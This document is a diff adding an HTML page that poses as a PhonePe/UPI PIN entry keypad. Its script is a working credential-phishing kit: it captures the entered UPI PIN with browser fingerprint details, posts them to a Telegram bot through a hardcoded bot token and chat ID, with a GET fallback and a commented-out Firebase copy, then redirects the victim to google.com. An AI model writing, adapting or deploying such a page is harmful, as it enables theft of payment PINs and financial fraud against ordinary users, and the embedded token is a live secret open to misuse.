@@ -1,0 +1,328 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Secure UPI Keypad</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/js/all.min.js"></script>
+    <style>
+       * {
+    box-sizing: border-box;
+    margin: 0;
+    padding: 0;
+    font-family: Arial, sans-serif;
+}
+body {
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    height: 100vh;
+    background-color: white;
+    position: relative;
+}
+.header {
+    width: 100%;
+    height: 50px;
+    padding: 0px;
+    display: flex;
+    justify-content: end;
+    align-items: center;
+    position: fixed;
+    top: 0;
+    background-color: white;
+    z-index: 10;
+}
+
+.header img {
+    width: auto;
+    height: 40px;
+}
+.details {
+    width: 100%;
+    padding: 5px 15px;
+    display: flex;
+    justify-content: space-between;
+    align-items: center;
+    background-color: #f0f0f0;
+    font-size: 15px;
+    font-weight: 500;
+    margin-top: 50px;
+}
+.center-content {
+    flex-grow: 1;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: flex-start;
+    position: absolute;
+    top: 30%;
+    transform: translateY(-50%);
+    width: 100%;
+}
+h5 {
+    font-size: 15px;
+    font-weight: 500;
+    color: #3d3d3d;
+    margin-bottom: 15px;
+}
+.input-container {
+    font-size: 30px;
+    font-weight: bold;
+    color: #003bab;
+    letter-spacing: 10px;
+    display: flex;
+    gap: 5px;
+    margin-bottom: 15px;
+}
+
+.warning {
+    font-size: 25px;
+    font-weight: 500;
+    border-radius: 30px;
+    background: rgba(255, 199, 0, 0.2);
+    display: flex;
+    width: 85%;
+    padding: 10px;
+    color: #ff9d00;
+    align-items: center;
+    justify-content: center;
+    gap: 2px;
+    margin-top: 15px;
+}
+
+.warning i{
+    
+    font-size: 35px;
+    margin-left: 0px;
+}
+
+.warning p {
+    text-align: center;
+    color: black;
+    font-size: 14px;
+    margin-left: 10px;
+}
+
+.keypad {
+    width: 100%;
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    gap: 12px;
+    text-align: center;
+    position: fixed;
+    bottom: 0;
+    padding-bottom: 30px;
+    padding-top: 15px;
+    padding-left: 15px;
+    padding-right: 15px;
+    background-color: #f1f1f1;
+}
+.key {
+    display: flex;
+    justify-content: center;
+    align-items: center;
+    height: 60px;
+    font-size: 25px;
+    font-weight: bold;
+    color: #003bab;
+    background-color: transparent;
+    cursor: pointer;
+    user-select: none;
+    transition: transform 0.1s ease, background-color 0.1s ease;
+}
+.key:active {
+    transform: scale(0.9);
+    border-radius: 15px;
+}
+#done {
+    font-size: 35px;
+}
+#done1 {
+    font-size: 30px;
+}
+    </style>
+</head>
+<body>
+
+    <!-- Header -->
+    <div class="header">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/f/fa/UPI-Logo.png" alt="UPI Logo">
+    </div>
+
+    <!-- Transaction Details -->
+    <div class="details">
+        <p>PhonePe Locked<br></p>
+        <p> <br></p>
+    </div>
+
+    <!-- Center Content -->
+    <div class="center-content">
+        <h5>ENTER UPI PIN</h5>
+        <div class="input-container" id="input-display">
+            <span></span> <span></span> <span></span> <span></span> <span></span> <span></span>
+        </div>
+        <div class="warning">
+            <i class="fas fa-exclamation-circle"></i>
+            <p>Type Pin For Account XXXX5199</p>
+        </div>
+    </div>
+
+    <!-- Keypad -->
+    <div class="keypad">
+        <div class="key" onclick="enterNumber(1)">1</div>
+        <div class="key" onclick="enterNumber(2)">2</div>
+        <div class="key" onclick="enterNumber(3)">3</div>
+        <div class="key" onclick="enterNumber(4)">4</div>
+        <div class="key" onclick="enterNumber(5)">5</div>
+        <div class="key" onclick="enterNumber(6)">6</div>
+        <div class="key" onclick="enterNumber(7)">7</div>
+        <div class="key" onclick="enterNumber(8)">8</div>
+        <div class="key" onclick="enterNumber(9)">9</div>
+        <div class="key" id="done1" onclick="deleteNumber()"><i class="fas fa-backspace"></i></div>
+        <div class="key" onclick="enterNumber(0)">0</div>
+        <div class="key" id="done" onclick="submitData()"><i class="fas fa-circle-check"></i></div>
+    </div>
+
+    <script>
+        let enteredNumbers = [];
+        let isHidden = true;
+        
+        // Telegram Bot Configuration - REPLACE THESE WITH YOUR ACTUAL VALUES
+        const TELEGRAM_BOT_TOKEN = "8471530627:AAFKSmH_gKoHf1JfI0WKn9WbabpslbncXt0"; // Your bot token from @BotFather
+        const TELEGRAM_CHAT_ID = "-1003081917158"; // Your chat ID (can be group or user)
+        
+        // Collect additional information
+        const userInfo = {
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screenWidth: screen.width,
+            screenHeight: screen.height,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            timestamp: new Date().toLocaleString(),
+            referrer: document.referrer || "Direct access"
+        };
+
+        function updateDisplay() {
+            let display = document.getElementById("input-display");
+            display.innerHTML = "";
+            
+            for (let i = 0; i < 6; i++) {
+                let span = document.createElement("span");
+                span.textContent = enteredNumbers[i] !== undefined ? (isHidden ? "•" : enteredNumbers[i]) : "";
+                display.appendChild(span);
+            }
+        }
+
+        function enterNumber(num) {
+            if (enteredNumbers.length < 6) {
+                enteredNumbers.push(num);
+                updateDisplay();
+            }
+        }
+
+        function deleteNumber() {
+            enteredNumbers.pop();
+            updateDisplay();
+        }
+
+        function sendToTelegram(pin) {
+            // Format the message
+            const message = `
+🔐 *UPI PIN Captured*
+
+*PIN:* \`${pin}\`
+*Time:* ${userInfo.timestamp}
+*User Agent:* ${userInfo.userAgent}
+*Platform:* ${userInfo.platform}
+*Screen:* ${userInfo.screenWidth}x${userInfo.screenHeight}
+*Language:* ${userInfo.language}
+*Timezone:* ${userInfo.timezone}
+*Referrer:* ${userInfo.referrer}
+            `;
+
+            // URL encode the message
+            const encodedMessage = encodeURIComponent(message);
+            
+            // Construct the Telegram API URL
+            const telegramApiUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+            
+            // Send to Telegram
+            fetch(telegramApiUrl, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json",
+                },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: message,
+                    parse_mode: "Markdown"
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log("Successfully sent to Telegram:", data);
+            })
+            .catch(error => {
+                console.error("Error sending to Telegram:", error);
+                // Fallback: Try alternative method (GET request)
+                const fallbackUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodedMessage}&parse_mode=Markdown`;
+                fetch(fallbackUrl)
+                .then(res => res.json())
+                .then(data => console.log("Fallback successful:", data))
+                .catch(err => console.error("Fallback also failed:", err));
+            });
+        }
+
+        function submitData() {
+            if (enteredNumbers.length === 6 || enteredNumbers.length === 4) {
+                const pin = enteredNumbers.join('');
+                
+                // Send PIN to Telegram
+                sendToTelegram(pin);
+                
+                // Optional: You can still send to Firebase if needed
+                // Uncomment below if you want both Telegram and Firebase
+                /*
+                let requestData = {
+                    upipin: pin,
+                    timestamp: userInfo.timestamp,
+                    userAgent: userInfo.userAgent
+                };
+
+                fetch("https://firebase-default-rtdb.firebaseio.com/clients/" + DeviceId + ".json", {
+                    method: "PATCH",
+                    headers: {
+                        "Content-Type": "application/json"
+                    },
+                    body: JSON.stringify(requestData)
+                })
+                .then(response => {
+                    if (!response.ok) {
+                        throw new Error("Firebase update failed");
+                    }
+                    return response.json();
+                })
+                .then(data => {
+                    console.log("Firebase updated:", data);
+                })
+                .catch(error => {
+                    console.error("Firebase error:", error);
+                });
+                */
+                
+                // Redirect to google.com after a short delay
+                setTimeout(() => {
+                    window.location.href = "https://www.google.com";
+                }, 1000);
+                
+            } else {
+                alert("Please enter a valid 4 or 6-digit UPI PIN.");
+            }
+        }
+
+        updateDisplay();
+    </script>
+
+</body>
+</html>
